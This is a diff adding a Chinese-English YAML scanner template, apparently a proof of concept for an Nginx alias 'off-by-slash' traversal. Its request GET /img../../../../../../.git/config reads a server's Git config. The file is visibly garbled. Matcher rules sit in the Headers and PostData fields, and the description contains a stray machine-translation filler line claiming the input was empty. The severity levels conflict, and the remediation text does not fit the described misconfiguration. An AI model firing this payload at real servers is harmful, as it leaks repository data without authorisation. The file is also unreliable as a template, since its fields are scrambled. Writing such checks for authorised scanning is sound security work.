@@ -1,0 +1,74 @@
+Id:
+VulnIde: 'vuln-Tss-0935-2'
+Name: 'Nginx按斜线关闭暴露Git配置git-config-nginxoffbyslash3_Nginx off-by-slash exposes Git config'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/img../../../../../../.git/config'
+    Headers: |-
+      matchers: 
+    PostData: |-
+      - type: word
+      words:
+      - '[core]'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      [core]
+      repositoryformatversion
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Nginx按斜线关闭暴露Git配置git-config-nginxoffbyslash3_Nginx off-by-slash exposes Git config
+
+  你提供的文本内容似乎为空。请提供需要翻译的内容，我将尽力帮助你翻译。
+
+  id: git-config-nginxoffbyslash3
+  info:
+  name: Nginx off-by-slash exposes Git config
+  author: organiccrap
+  severity: medium
+  description: Nginx off-by-slash vulnerability exposes Git configuration.
+  tags: config,exposure
+  reference: |
+  - https://twitter.com/Random_Robbie/status/1262676628167110656
+  - https://github.com/PortSwigger/nginx-alias-traversal/blob/master/off-by-slash.py
+
+  requests:
+  - raw:
+  - |
+  GET /img../../../../../../.git/config HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55
+  matchers:
+  - type: word
+  words:
+  - '[core]'
+
+
+
+
+  git-config-nginxoffbyslash-3.yaml
+  【判定依据】响应体出现 `[core]`、`repositoryformatversion`（Git 配置段标记）——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-26410）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/PortSwigger/nginx-alias-traversal/blob/master/off-by-slash.py'
+PocType: yaml
+PocNum: 1
+Hash: ""
